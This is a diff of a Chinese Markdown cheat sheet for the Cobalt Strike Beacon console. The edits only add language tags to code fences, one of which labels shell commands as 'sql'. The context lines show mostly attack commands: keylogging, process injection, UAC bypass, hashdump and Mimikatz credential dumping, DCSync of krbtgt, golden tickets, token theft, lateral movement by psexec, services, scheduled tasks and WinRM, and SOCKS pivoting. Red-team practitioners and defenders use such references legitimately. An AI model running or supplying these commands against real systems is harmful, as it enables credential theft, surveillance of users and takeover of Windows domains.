@@ -8,7 +8,7 @@
 
 ### 进入与管理
 
-```
+```text
 # 进入 Beacon 控制台
 右击会话 → interact
 
@@ -21,7 +21,7 @@ Session   → 会话管理（sleep、退出、备注）
 
 ### 通信模式控制
 
-```
+```text
 # 异步模式（默认）
 sleep 60          # 每 60 秒回连一次
 sleep 60 50       # 60 秒基础，50% 抖动（实际 30-60 秒随机）
@@ -41,7 +41,7 @@ Beacon 是异步 Payload，命令不会立即执行而是在下次 check in 时�
 
 ### 系统命令
 
-```
+```bash
 # 通过 cmd.exe 执行（有回显）
 shell ipconfig
 shell whoami /groups
@@ -61,7 +61,7 @@ ls
 
 ### PowerShell 命令
 
-```
+```powershell
 # 通过 powershell.exe 执行
 powershell Get-Process
 powershell Get-Help Get-Process
@@ -79,7 +79,7 @@ psinject <pid> <arch> <command>
 
 ### .NET 程序集执行
 
-```
+```text
 # 内存加载 .NET 可执行文件
 execute-assembly <local_path_to_exe> [arguments]
 # 示例：
@@ -89,7 +89,7 @@ execute-assembly /tools/SharpHound.exe --CollectionMethod All
 
 ### 环境变量
 
-```
+```text
 setenv <name> <value>
 ```
 
@@ -99,7 +99,7 @@ setenv <name> <value>
 
 ### 文件浏览器
 
-```
+```text
 # 图形化文件浏览
 右击会话 → Explore → File Browser
 # 彩色文件夹 = 已缓存内容
@@ -108,7 +108,7 @@ setenv <name> <value>
 
 ### 文件下载
 
-```
+```text
 download <remote_file>          # 下载文件到 TeamServer
 downloads                       # 查看当前下载列表
 cancel <filename>               # 取消下载（支持通配符）
@@ -120,7 +120,7 @@ cancel <filename>               # 取消下载（支持通配符）
 
 ### 文件上传
 
-```
+```text
 upload <local_file>             # 上传到目标当前目录
 timestomp <file_a> <file_b>    # 将 file_a 的时间戳改为与 file_b 一致
 ```
@@ -131,7 +131,7 @@ timestomp <file_a> <file_b>    # 将 file_a 的时间戳改为与 file_b 一致
 
 ### 进程操作
 
-```
+```text
 ps                              # 列出所有进程
 kill <pid>                      # 结束进程
 
@@ -142,7 +142,7 @@ jobkill <job_id>                # 停止指定任务
 
 ### 进程注入
 
-```
+```text
 # 注入 shellcode 到进程
 inject <pid> <x86|x64> <listener>
 
@@ -161,7 +161,7 @@ dllload <pid> <remote_dll_path>
 
 ### Spawn 控制
 
-```
+```text
 # 派生新会话
 spawn <listener>
 spawn <arch> <listener>
@@ -180,7 +180,7 @@ spawnto
 
 ### 屏幕截图
 
-```
+```text
 screenshot                              # 截取一次屏幕
 screenshot <pid>                        # 注入到 x86 进程截图
 screenshot <pid> x64                    # 注入到 x64 进程截图
@@ -192,7 +192,7 @@ screenshot <pid> <arch> <seconds>       # 持续截图指定秒数
 
 ### 键盘记录
 
-```
+```text
 keylogger                               # 注入临时进程
 keylogger <pid>                         # 注入 x86 进程
 keylogger <pid> x64                     # 注入 x64 进程
@@ -203,7 +203,7 @@ keylogger <pid> x64                     # 注入 x64 进程
 
 ### 端口扫描
 
-```
+```text
 portscan <targets> <ports> <discovery>
 # discovery 方法：
 #   arp  — ARP 发现（适合同网段）
@@ -216,7 +216,7 @@ portscan <targets> <ports> <discovery>
 
 ### 浏览器转发
 
-```
+```text
 # 条件：目标正在使用 IE 浏览器
 # 右击会话 → Explore → Browser Pivot
 # 选择可注入的进程（带对勾标记），设置代理端口
@@ -230,7 +230,7 @@ portscan <targets> <ports> <discovery>
 
 ### UAC Bypass
 
-```
+```text
 # 查看当前权限等级
 shell whoami /groups
 
@@ -249,7 +249,7 @@ bypassuac
 
 ### 系统权限
 
-```
+```text
 # 本地管理员（高权限）→ SYSTEM
 getsystem
 
@@ -260,7 +260,7 @@ spawnas <domain\user> <password> <listener>
 
 ### PowerUp 提权
 
-```
+```text
 # 导入 PowerUp 脚本
 powershell-import PowerUp.ps1
 
@@ -282,7 +282,7 @@ powershell Invoke-AllChecks
 
 ### 本地凭据
 
-```
+```text
 # 导出 SAM 哈希
 hashdump
 
@@ -296,7 +296,7 @@ View → Credentials
 
 ### Mimikatz 高级用法
 
-```
+```text
 # 基本格式
 mimikatz <module::command>          # 当前权限
 mimikatz !<module::command>         # 强制 SYSTEM
@@ -324,7 +324,7 @@ mimikatz process::resume <pid>      # 恢复进程
 
 ### DCSync 攻击
 
-```
+```text
 # 远程复制域控数据库中的哈希
 # 需要域管理员或等效权限
 mimikatz lsadump::dcsync /user:krbtgt
@@ -337,7 +337,7 @@ mimikatz lsadump::dcsync /user:Administrator
 
 ### 令牌窃取
 
-```
+```text
 # 1. 列出进程，找到目标用户的进程
 ps
 
@@ -356,7 +356,7 @@ rev2self
 
 ### 凭据伪造
 
-```
+```text
 # 已知明文密码
 make_token <DOMAIN\user> <password>
 
@@ -373,7 +373,7 @@ shell net use \\host\C$ /USER:DOMAIN\user password
 
 ### Kerberos 票据
 
-```
+```text
 # 查看当前票据
 shell klist
 
@@ -386,7 +386,7 @@ kerberos_ticket_use <ticket_file>
 
 ### 黄金票据
 
-```
+```text
 # 前提条件：
 # 1. 目标用户名和域名
 # 2. 域 SID（whoami /user，去掉最后一组数字）
@@ -407,7 +407,7 @@ powershell Invoke-Command -computer DC -ScriptBlock {whoami}
 
 ### 自动化横向命令
 
-```
+```text
 # 服务执行（落地可执行文件）
 psexec <target> <listener>
 psexec64 <target> <listener>
@@ -428,7 +428,7 @@ View → Targets → 右击目标 → Jump → 选择方式和 Listener
 
 ### 手动横向（方法一：Windows 服务）
 
-```
+```sql
 # 1. 生成 Windows Service EXE（注意是 Service 类型）
 # 2. 上传到目标
 upload beacon_svc.exe
@@ -448,7 +448,7 @@ shell del \\target\C$\Windows\Temp\beacon_svc.exe
 
 ### 手动横向（方法二：计划任务）
 
-```
+```text
 # 1. 生成 Windows EXE（非 Service 类型）
 # 2. 上传并复制到目标
 shell copy beacon.exe \\target\C$\Windows\Temp\
@@ -465,7 +465,7 @@ link <target>
 
 ### WinRM 远程命令
 
-```
+```powershell
 # 直接执行命令（无需上传文件）
 powershell Invoke-Command -ComputerName <target> -ScriptBlock {whoami}
 
@@ -482,7 +482,7 @@ powershell import-module C:\Invoke-Mimikatz.ps1 ; Invoke-Mimikatz -ComputerName 
 
 ### 基础枚举命令
 
-```
+```text
 # 当前域
 net view /domain
 shell net view /domain
@@ -512,7 +512,7 @@ shell net view \\<hostname>
 
 ### PowerView 枚举
 
-```
+```powershell
 # 导入 PowerView
 powershell-import PowerView.ps1
 
@@ -534,7 +534,7 @@ powershell Get-NetLocalGroup -Hostname <target>
 
 ### 用户枚举
 
-```
+```text
 # 域管理员
 shell net group "enterprise admins" /domain
 shell net group "domain admins" /domain
@@ -555,7 +555,7 @@ shell dir \\<target>\C$
 
 ### SOCKS 代理
 
-```
+```text
 # 开启（在已上线主机上）
 sleep 0                         # 先进入交互模式
 socks <port>                    # 开启 SOCKS4a 代理
@@ -581,7 +581,7 @@ socks stop
 
 ### 反向端口转发
 
-```
+```text
 # 用于不出网主机上线
 # 1. 右击已上线会话 → Pivoting → Listener
 # 2. CS 自动配置，设置名称后保存
@@ -596,7 +596,7 @@ socks stop
 
 ### 日志位置
 
-```
+```text
 # TeamServer 运行目录下的 logs 文件夹
 logs/
 ├── beacon_<id>.log          # Beacon 会话日志
@@ -606,7 +606,7 @@ logs/
 
 ### 报告生成
 
-```
+```text
 # Reporting 菜单
 活动报告 (Activity Report)       → 红队活动时间表
 主机报告 (Hosts Report)          → 主机信息、凭据、服务汇总
